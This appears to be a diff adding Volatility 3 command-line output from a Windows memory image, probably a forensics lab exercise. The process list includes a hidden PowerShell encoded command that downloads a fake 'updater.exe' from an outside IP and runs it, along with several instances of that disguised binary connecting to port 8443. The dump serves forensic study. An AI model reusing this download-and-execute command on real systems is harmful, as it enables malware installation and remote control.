@@ -1,0 +1,152 @@
+Volatility 3 Framework 2.28.2
+
+PID	Process	Args
+
+4	System	-
+92	Registry	-
+328	smss.exe	\SystemRoot\System32\smss.exe
+436	csrss.exe	%SystemRoot%\system32\csrss.exe ObjectDirectory=\Windows SharedSection=1024,20480,768 Windows=On SubSystemType=Windows ServerDll=basesrv,1 ServerDll=winsrv:UserServerDllInitialization,3 ServerDll=sxssrv,4 ProfileControl=Off MaxRequestThreads=16
+516	wininit.exe	wininit.exe
+536	csrss.exe	%SystemRoot%\system32\csrss.exe ObjectDirectory=\Windows SharedSection=1024,20480,768 Windows=On SubSystemType=Windows ServerDll=basesrv,1 ServerDll=winsrv:UserServerDllInitialization,3 ServerDll=sxssrv,4 ProfileControl=Off MaxRequestThreads=16
+612	winlogon.exe	winlogon.exe
+652	services.exe	C:\Windows\system32\services.exe
+668	lsass.exe	C:\Windows\system32\lsass.exe
+776	svchost.exe	C:\Windows\system32\svchost.exe -k DcomLaunch -p
+784	fontdrvhost.ex	"fontdrvhost.exe"
+792	fontdrvhost.ex	"fontdrvhost.exe"
+884	svchost.exe	C:\Windows\system32\svchost.exe -k RPCSS -p
+936	svchost.exe	C:\Windows\system32\svchost.exe -k DcomLaunch -p -s LSM
+296	dwm.exe	"dwm.exe"
+384	svchost.exe	C:\Windows\system32\svchost.exe -k netsvcs -p -s DsmSvc
+728	svchost.exe	C:\Windows\system32\svchost.exe -k LocalServiceNoNetwork -p
+1032	svchost.exe	C:\Windows\System32\svchost.exe -k LocalServiceNetworkRestricted -p -s lmhosts
+1124	svchost.exe	C:\Windows\System32\svchost.exe -k LocalSystemNetworkRestricted -p -s NcbService
+1140	svchost.exe	C:\Windows\system32\svchost.exe -k LocalServiceNetworkRestricted -p -s TimeBrokerSvc
+1216	svchost.exe	C:\Windows\System32\svchost.exe -k LocalServiceNetworkRestricted -p -s EventLog
+1236	svchost.exe	C:\Windows\system32\svchost.exe -k netsvcs -p -s Schedule
+1268	svchost.exe	C:\Windows\system32\svchost.exe -k netsvcs -p -s ProfSvc
+1308	svchost.exe	C:\Windows\system32\svchost.exe -k LocalService -p -s DispBrokerDesktopSvc
+1348	svchost.exe	C:\Windows\system32\svchost.exe -k LocalService -p -s nsi
+1420	svchost.exe	C:\Windows\system32\svchost.exe -k netsvcs -p -s UserManager
+1452	svchost.exe	C:\Windows\system32\svchost.exe -k LocalServiceNetworkRestricted -p -s Dhcp
+1600	svchost.exe	C:\Windows\System32\svchost.exe -k NetworkService -p -s NlaSvc
+1696	svchost.exe	C:\Windows\system32\svchost.exe -k LocalSystemNetworkRestricted -p -s SysMain
+1704	svchost.exe	C:\Windows\system32\svchost.exe -k LocalService -p -s EventSystem
+1716	svchost.exe	C:\Windows\System32\svchost.exe -k netsvcs -p -s Themes
+1756	svchost.exe	C:\Windows\System32\svchost.exe -k LocalService -p -s netprofm
+1780	MemCompression	-
+1820	svchost.exe	C:\Windows\system32\svchost.exe -k netsvcs -p -s SENS
+1876	svchost.exe	C:\Windows\System32\svchost.exe -k LocalSystemNetworkRestricted -p -s AudioEndpointBuilder
+1892	svchost.exe	C:\Windows\system32\svchost.exe -k LocalService -p -s FontCache
+1904	svchost.exe	C:\Windows\system32\svchost.exe -k LocalService -p
+1984	svchost.exe	C:\Windows\System32\svchost.exe -k LocalServiceNetworkRestricted -p
+1940	svchost.exe	C:\Windows\system32\svchost.exe -k NetworkService -p -s Dnscache
+1808	svchost.exe	C:\Windows\System32\svchost.exe -k LocalServiceNetworkRestricted -p
+1620	svchost.exe	C:\Windows\system32\svchost.exe -k LocalServiceNetworkRestricted -p
+2068	svchost.exe	C:\Windows\system32\svchost.exe -k appmodel -p -s StateRepository
+2236	svchost.exe	C:\Windows\System32\svchost.exe -k netsvcs -p -s ShellHWDetection
+2356	spoolsv.exe	C:\Windows\System32\spoolsv.exe
+2416	svchost.exe	C:\Windows\system32\svchost.exe -k LocalServiceNoNetworkFirewall -p
+2468	svchost.exe	C:\Windows\System32\svchost.exe -k NetworkService -p -s LanmanWorkstation
+2664	svchost.exe	C:\Windows\System32\svchost.exe -k utcsvc -p
+2672	svchost.exe	C:\Windows\system32\svchost.exe -k NetworkService -p -s CryptSvc
+2712	qemu-ga.exe	"C:\Program Files\Qemu-ga\qemu-ga.exe" -d --retry-path
+2724	vdservice.exe	"C:\Program Files\Spice Agent\vdservice.exe"
+2740	MsMpEng.exe	"C:\Program Files\Windows Defender\MsMpEng.exe"
+2796	vdagent.exe	C:\Program Files\Spice Agent\vdagent.exe
+2812	svchost.exe	C:\Windows\system32\svchost.exe -k netsvcs -p -s Winmgmt
+2832	svchost.exe	C:\Windows\system32\svchost.exe -k netsvcs -p -s WpnService
+2844	svchost.exe	C:\Windows\System32\svchost.exe -k LocalSystemNetworkRestricted -p -s TrkWks
+2852	svchost.exe	C:\Windows\system32\svchost.exe -k LocalService -p -s SstpSvc
+2860	svchost.exe	C:\Windows\System32\svchost.exe -k LocalServiceNoNetwork -p -s DPS
+2884	svchost.exe	C:\Windows\system32\svchost.exe -k netsvcs -p -s LanmanServer
+3032	svchost.exe	C:\Windows\System32\svchost.exe -k NetSvcs -p -s iphlpsvc
+2804	blnsvr.exe	"C:\Program Files\Virtio-Win\Balloon\blnsvr.exe"
+3112	svchost.exe	C:\Windows\System32\svchost.exe -k LocalService -p -s WdiServiceHost
+3244	svchost.exe	C:\Windows\System32\svchost.exe -k netsvcs
+3560	WmiPrvSE.exe	C:\Windows\system32\wbem\wmiprvse.exe
+3704	svchost.exe	C:\Windows\System32\svchost.exe -k LocalServiceNetworkRestricted -s RmSvc
+3956	svchost.exe	C:\Windows\System32\svchost.exe -k netsvcs -p -s BITS
+3996	svchost.exe	C:\Windows\system32\svchost.exe -k LocalServiceAndNoImpersonation -p -s SSDPSRV
+2684	sihost.exe	sihost.exe
+2104	svchost.exe	C:\Windows\system32\svchost.exe -k UnistackSvcGroup -s CDPUserSvc
+2488	NisSrv.exe	"C:\Program Files\Windows Defender\NisSrv.exe"
+2748	svchost.exe	C:\Windows\system32\svchost.exe -k UnistackSvcGroup -s WpnUserService
+4152	svchost.exe	C:\Windows\system32\svchost.exe -k netsvcs -p -s TokenBroker
+4188	MicrosoftEdgeU	"C:\Program Files (x86)\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe" /c
+4284	taskhostw.exe	taskhostw.exe {222A245B-E637-4AE9-A93F-A59CA119A75E}
+4380	svchost.exe	C:\Windows\System32\svchost.exe -k LocalSystemNetworkRestricted -p -s TabletInputService
+4436	ctfmon.exe	"ctfmon.exe"
+4476	svchost.exe	C:\Windows\system32\svchost.exe -k LocalService -p -s CDPSvc
+4564	userinit.exe	-
+4592	explorer.exe	C:\Windows\Explorer.EXE
+4768	svchost.exe	C:\Windows\system32\svchost.exe -k ClipboardSvcGroup -p -s cbdhsvc
+4964	SearchIndexer.	C:\Windows\system32\SearchIndexer.exe /Embedding
+4628	StartMenuExper	"C:\Windows\SystemApps\Microsoft.Windows.StartMenuExperienceHost_cw5n1h2txyewy\StartMenuExperienceHost.exe" -ServerName:App.AppXywbrabmsek0gm3tkwpr5kwzbs55tkqay.mca
+4804	svchost.exe	C:\Windows\System32\svchost.exe -k LocalService -p -s LicenseManager
+5284	RuntimeBroker.	C:\Windows\System32\RuntimeBroker.exe -Embedding
+5504	SearchApp.exe	"C:\Windows\SystemApps\Microsoft.Windows.Search_cw5n1h2txyewy\SearchApp.exe" -ServerName:CortanaUI.AppX8z9r6jm96hw4bsbneegw0kyxx296wr9t.mca
+5736	RuntimeBroker.	C:\Windows\System32\RuntimeBroker.exe -Embedding
+6136	SkypeBackgroun	"C:\Program Files\WindowsApps\Microsoft.SkypeApp_14.53.77.0_x64__kzf8qxf38zg5c\SkypeBackgroundHost.exe" -ServerName:SkypeBackgroundHost
+4612	svchost.exe	C:\Windows\system32\svchost.exe -k WbioSvcGroup -s WbioSrvc
+3664	svchost.exe	C:\Windows\system32\svchost.exe -k netsvcs -p -s Appinfo
+540	RuntimeBroker.	C:\Windows\System32\RuntimeBroker.exe -Embedding
+6204	WmiPrvSE.exe	C:\Windows\system32\wbem\wmiprvse.exe
+6636	SecurityHealth	"C:\Windows\System32\SecurityHealthSystray.exe" 
+6664	SecurityHealth	C:\Windows\system32\SecurityHealthService.exe
+6732	OneDrive.exe	"C:\Users\ratz\AppData\Local\Microsoft\OneDrive\OneDrive.exe" /background
+6848	ShellExperienc	"C:\Windows\SystemApps\ShellExperienceHost_cw5n1h2txyewy\ShellExperienceHost.exe" -ServerName:App.AppXtk181tbxbce2qsex02s8tw7hfxa9xb3t.mca
+6960	RuntimeBroker.	C:\Windows\System32\RuntimeBroker.exe -Embedding
+6020	ApplicationFra	C:\Windows\system32\ApplicationFrameHost.exe -Embedding
+3872	WinStore.App.e	"C:\Program Files\WindowsApps\Microsoft.WindowsStore_11910.1002.5.0_x64__8wekyb3d8bbwe\WinStore.App.exe" -ServerName:App.AppXc75wvwned5vhz4xyxxecvgdjhdkgsdza.mca
+4872	RuntimeBroker.	C:\Windows\System32\RuntimeBroker.exe -Embedding
+4792	SgrmBroker.exe	C:\Windows\system32\SgrmBroker.exe
+5340	svchost.exe	C:\Windows\System32\svchost.exe -k LocalSystemNetworkRestricted -p -s StorSvc
+5332	svchost.exe	C:\Windows\system32\svchost.exe -k netsvcs -p -s UsoSvc
+3428	svchost.exe	C:\Windows\System32\svchost.exe -k LocalServiceNetworkRestricted -p -s wscsvc
+1040	svchost.exe	C:\Windows\system32\svchost.exe -k UnistackSvcGroup
+3264	svchost.exe	-
+3056	svchost.exe	C:\Windows\system32\svchost.exe -k wusvcs -p -s WaaSMedicSvc
+2288	TextInputHost.	"C:\Windows\SystemApps\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\TextInputHost.exe" -ServerName:InputApp.AppXjd5de1g66v206tj52m9d0dtpppx4cgpn.mca
+1668	dllhost.exe	C:\Windows\system32\DllHost.exe /Processid:{973D20D7-562D-44B9-B70B-5A0F49CCDF3F}
+4824	svchost.exe	C:\Windows\system32\svchost.exe -k LocalService -p -s BthAvctpSvc
+6380	msedge.exe	-
+5060	svchost.exe	C:\Windows\system32\svchost.exe -k LocalSystemNetworkRestricted -p -s PcaSvc
+3224	svchost.exe	C:\Windows\system32\svchost.exe -k LocalSystemNetworkRestricted -p -s DisplayEnhancementService
+1976	svchost.exe	C:\Windows\system32\svchost.exe -k netsvcs -p -s lfsvc
+1592	msedge.exe	-
+2736	msedge.exe	-
+4576	svchost.exe	C:\Windows\System32\svchost.exe -k netsvcs -p
+7052	SystemSettings	"C:\Windows\ImmersiveControlPanel\SystemSettings.exe" -ServerName:microsoft.windows.immersivecontrolpanel
+6396	UserOOBEBroker	C:\Windows\System32\oobe\UserOOBEBroker.exe -Embedding
+4728	msedge.exe	-
+5032	msedge.exe	-
+1188	Microsoft.Phot	"C:\Program Files\WindowsApps\Microsoft.Windows.Photos_2019.19071.12548.0_x64__8wekyb3d8bbwe\Microsoft.Photos.exe" -ServerName:App.AppXzst44mncqdg84v7sv6p7yznqwssy6f7f.mca
+1248	RuntimeBroker.	C:\Windows\System32\RuntimeBroker.exe -Embedding
+3508	svchost.exe	C:\Windows\system32\svchost.exe -k LocalServiceNetworkRestricted -p -s WinHttpAutoProxySvc
+3020	cmd.exe	"C:\Windows\system32\cmd.exe" 
+6000	conhost.exe	\??\C:\Windows\system32\conhost.exe 0x4
+7044	cmd.exe	"C:\Windows\system32\cmd.exe" 
+944	conhost.exe	\??\C:\Windows\system32\conhost.exe 0x4
+6168	cmd.exe	"C:\Windows\system32\cmd.exe" 
+6984	conhost.exe	\??\C:\Windows\system32\conhost.exe 0x4
+5232	cmd.exe	"C:\Windows\system32\cmd.exe" 
+5668	conhost.exe	\??\C:\Windows\system32\conhost.exe 0x4
+4376	updater.exe	"C:\Users\ratz\AppData\Roaming\Microsoft\Updater\updater.exe"  11.0.0.180 8443 
+2268	cmd.exe	"C:\Windows\system32\cmd.exe" 
+3792	conhost.exe	\??\C:\Windows\system32\conhost.exe 0x4
+32	updater.exe	"C:\Users\ratz\AppData\Roaming\Microsoft\Updater\updater.exe"  11.0.0.180 8443
+5568	updater.exe	"C:\Users\ratz\AppData\Roaming\Microsoft\Updater\updater.exe" 11.0.0.180 8443 
+5404	conhost.exe	\??\C:\Windows\system32\conhost.exe 0x4
+2596	notepad.exe	"C:\Windows\system32\notepad.exe" 
+4600	kubectl.exe	"C:\Users\ratz\lab\kubectl.exe" --kubeconfig C:\Users\ratz\.kube\config get pods -n finance 
+2352	conhost.exe	\??\C:\Windows\system32\conhost.exe 0x4
+4292	svchost.exe	C:\Windows\System32\svchost.exe -k LocalSystemNetworkRestricted -p -s WdiSystemHost
+1476	taskhostw.exe	taskhostw.exe
+5176	audiodg.exe	C:\Windows\system32\AUDIODG.EXE 0x4f4
+5952	WmiPrvSE.exe	C:\Windows\system32\wbem\wmiprvse.exe
+6576	SearchProtocol	"C:\Windows\system32\SearchProtocolHost.exe" Global\UsGthrFltPipeMssGthrPipe8_ Global\UsGthrCtrlFltPipeMssGthrPipe8 1 -2147483646 "Software\Microsoft\Windows Search" "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT; MS Search 4.0 Robot)" "C:\ProgramData\Microsoft\Search\Data\Temp\usgthrsvc" "DownLevelDaemon" 
+4972	SearchFilterHo	"C:\Windows\system32\SearchFilterHost.exe" 0 800 804 812 8192 808 784 
+3576	powershell.exe	powershell  -NoProfile -WindowStyle Hidden -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnAA0ACgAkAHAAPQAnAEMAOgBcAFUAcwBlAHIAcwBcAHIAYQB0AHoAXABBAHAAcABEAGEAdABhAFwAUgBvAGEAbQBpAG4AZwBcAE0AaQBjAHIAbwBzAG8AZgB0AFwAVQBwAGQAYQB0AGUAcgBcAHUAcABkAGEAdABlAHIALgBlAHgAZQAnAA0ACgB0AHIAeQAgAHsAIABJAEUAWAAgACgATgBlAHcALQBPAGIAagBlAGMAdAAgAE4AZQB0AC4AVwBlAGIAQwBsAGkAZQBuAHQAKQAuAEQAbwB3AG4AbABvAGEAZABGAGkAbABlACgAJwBoAHQAdABwADoALwAvADEAMQAuADAALgAwAC4AMQA4ADAAOgA4ADAAOAAwAC8AdQBwAGQAYQB0AGUAcgAuAGUAeABlACcALAAgACQAcAApACAAfQAgAGMAYQB0AGMAaAAgAHsAfQANAAoAaQBmACAAKABUAGUAcwB0AC0AUABhAHQAaAAgACQAcAApACAAewAgAFMAdABhAHIAdAAtAFAAcgBvAGMAZQBzAHMAIAAtAEYAaQBsAGUAUABhAHQAaAAgACQAcAAgAC0AQQByAGcAdQBtAGUAbgB0AEwAaQBzAHQAIAAnADEAMQAuADAALgAwAC4AMQA4ADAAJwAsACcAOAA0ADQAMwAnACAALQBXAGkAbgBkAG8AdwBTAHQAeQBsAGUAIABIAGkAZABkAGUAbgAgAH0ADQAKAFMAdABhAHIAdAAtAFMAbABlAGUAcAAgAC0AUwBlAGMAbwBuAGQAcwAgADMANgAwADAADQAKAA==
+5676	updater.exe	"C:\Users\ratz\AppData\Roaming\Microsoft\Updater\updater.exe" 11.0.0.180 8443 
+3976	conhost.exe	\??\C:\Windows\system32\conhost.exe 0x4
